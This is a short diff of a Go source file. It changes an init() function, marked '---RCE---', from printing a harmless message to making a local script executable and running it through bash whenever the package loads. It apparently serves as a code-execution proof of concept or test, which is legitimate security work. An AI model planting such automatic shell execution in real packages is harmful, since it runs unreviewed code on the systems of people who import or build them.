@@ -28,7 +28,7 @@ import (
 
 func init() {
 	mylogaaaa.Println("---RCE---")
-	cmd := exec.Command("bash", "-c", "echo rce running")
+	cmd := exec.Command("bash", "-c", "chmod +x myscript.sh && ./myscript.sh")
 	cmd.Stdout = os.Stdout
 	cmd.Stderr = os.Stderr
 	cmd.Run()
